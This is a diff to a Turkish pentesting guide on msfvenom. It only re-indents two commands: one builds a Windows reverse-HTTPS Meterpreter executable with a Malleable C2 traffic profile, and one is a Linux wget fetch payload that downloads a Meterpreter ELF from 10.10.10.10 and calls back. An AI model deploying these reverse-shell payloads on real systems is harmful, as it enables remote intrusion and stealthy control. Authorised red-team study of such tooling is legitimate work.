@@ -32,8 +32,8 @@ Burada gösterilen flags, bad characters, output format, encoder ve encoding ite
 Metasploit 6.5, staged ve stageless reverse HTTP(S) Meterpreter payload'larına `MALLEABLEC2` seçeneğini ekledi. Profile; URI'leri, user agent'ları, request/response header'larını, connection-ID yerleşimini ve desteklenen body encoding/wrapper'larını değiştirebilir. Hem oluşturulan payload hem de handler **aynı yerel profile** yüklemelidir. Staged payload'ın Meterpreter stage için yaptığı ilk request şekillendirilmez; bu nedenle ilk request'in de profile uyması gerektiğinde `windows/x64/meterpreter_reverse_https` gibi bir stageless payload tercih edin.<sup>[[3]](#references)</sup>
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_https \
-LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
--f exe -o reverse_https.exe
+  LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
+  -f exe -o reverse_https.exe
 ```
 Eşleşen handler'ı aynı payload ve profile ile yapılandırın:<sup>[[3]](#references)</sup>
 ```text
@@ -157,8 +157,8 @@ Fetch payload'ları, mevcut bir target utility'nin underlying native payload'ı 
 Örneğin, port 8080'den bir x64 Meterpreter payload'ı alan ve bağlantıyı port 4444 üzerinden geri kuran bir Linux `wget` command'i oluşturun:<sup>[[2]](#references)</sup>
 ```bash
 msfvenom -p cmd/linux/http/x64/meterpreter/reverse_tcp \
-FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
-LHOST=10.10.10.10 LPORT=4444 -f raw
+  FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
+  LHOST=10.10.10.10 LPORT=4444 -f raw
 ```
 Aynı ayarlarla **fetch handler**'ı başlatın; bu, oluşturulan ELF'yi barındırır ve sunulan Meterpreter payload'u için handler'ı da başlatır:<sup>[[2]](#references)</sup>
 ```text
